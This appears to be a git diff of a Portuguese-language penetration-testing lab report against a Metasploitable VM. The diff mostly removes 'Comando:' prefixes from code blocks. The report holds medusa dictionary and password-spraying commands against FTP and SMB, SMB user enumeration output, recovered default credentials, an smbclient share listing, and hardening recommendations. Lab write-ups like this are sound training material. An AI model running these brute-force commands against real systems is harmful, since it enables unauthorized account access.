@@ -142,6 +142,9 @@ ftp> quit\
 ### Ataque de Dicionário com medusa
 ```bash
 Comando: medusa -h 192.168.56.102 -U /home/tokimara/users.txt -P /home/tokimara/pass.txt -M ftp -t 6 > saida-teste-medusa.txt
+
+```
+```bash
 cat saida-teste-medusa.txt | grep "ACCOUNT F"\
 ```
 \
@@ -154,7 +157,7 @@ cat saida-teste-medusa.txt | grep "ACCOUNT F"\
 2026-12-11 11:23:47 ACCOUNT FOUND: [ftp] Host: 192.168.56.102 User: msfadmin Password: msfadmin [SUCCESS]\
 
 ```bash
-Comando: ftp 192.168.56.102 
+ ftp 192.168.56.102 
 
 ``` 
 /
@@ -170,7 +173,7 @@ ftp> quit\
 221 Goodbye.\
 
 ```bash
-Comando: ftp 192.168.56.102 
+ftp 192.168.56.102 
 
 ``` 
 /
@@ -186,7 +189,7 @@ ftp> quit\
 221 Goodbye.\
 
 ```bash
-Comando: ftp 192.168.56.102 
+ftp 192.168.56.102 
 
 ``` 
 /
@@ -251,7 +254,7 @@ user:[tomcat55] rid:[0x4c4]\
 user:[sync] rid:[0x3f0]\
 user:[uucp] rid:[0x3fc]\
 ```bash
-Comando: medusa -h 192.168.56.102 -U smb_users.txt -P senha_spray.txt -M smbnt -t 2 -t 50 \
+medusa -h 192.168.56.102 -U smb_users.txt -P senha_spray.txt -M smbnt -t 2 -t 50 \
 ```
 2026-12-11 14:20:00 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: msfadmin (2 of 3, 2 complete) Password: 123456 (1 of 4 complete)\
 2026-12-11 14:20:00 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: msfadmin (2 of 3, 3 complete) Password: msfadmin (2 of 4 complete)\
@@ -262,11 +265,10 @@ Foi obtido acesso administrativo (ADMIN$ - Access Allowed) com a credencial msfa
 
 ### Comprovação de Acesso com smbclient
 ```bash
-Comando: smbclient -L \\192.168.56.102 -U msfadmin\
+smbclient -L \\192.168.56.102 -U msfadmin\
 ```
-/
-Password for [WORKGROUP\msfadmin]:\
-
+Password for [WORKGROUP\msfadmin]:
+\
 	Sharename       Type      Comment\
 	---------       ----      -------\
 	print$          Disk      Printer Drivers\
@@ -276,18 +278,18 @@ Password for [WORKGROUP\msfadmin]:\
 	ADMIN$          IPC       IPC Service (metasploitable server (Samba 3.0.20-Debian))\
 	msfadmin        Disk      Home Directories\
 Reconnecting with SMB1 for workgroup listing.\
-
+\
 	Server               Comment\
 	---------            -------\
-
+\
 	Workgroup            Master\
-	---------            -------\
+	---------            -------
 	WORKGROUP            METASPLOITABLE\
 
   🛡️ Recomendações
-
-    Políticas de senhas e usuários: reforçar a complexidade e rotação de senhas, remover credenciais padrão/fracas e restringir contas administrativas e acesso anônimo quando não forem necessários.\
-
-    Redução de superfície de ataque: manter no sistema apenas os serviços estritamente necessários e remover arquivos/diretórios sensíveis expostos (como /phpinfo.php).\
-
-    Correção de vulnerabilidades e atualizações: corrigir com brevidade as falhas/CVEs identificadas (incluindo mitigação contra Slowloris — CVE-2007-6750) e manter os softwares e serviços atualizados.\
+\
+    Políticas de senhas e usuários: reforçar a complexidade e rotação de senhas, remover credenciais padrão/fracas e restringir contas administrativas e acesso anônimo quando não forem necessários.
+\
+    Redução de superfície de ataque: manter no sistema apenas os serviços estritamente necessários e remover arquivos/diretórios sensíveis expostos (como /phpinfo.php).
+\
+ \   Correção de vulnerabilidades e atualizações: corrigir com brevidade as falhas/CVEs identificadas (incluindo mitigação contra Slowloris — CVE-2007-6750) e manter os softwares e serviços atualizados.\
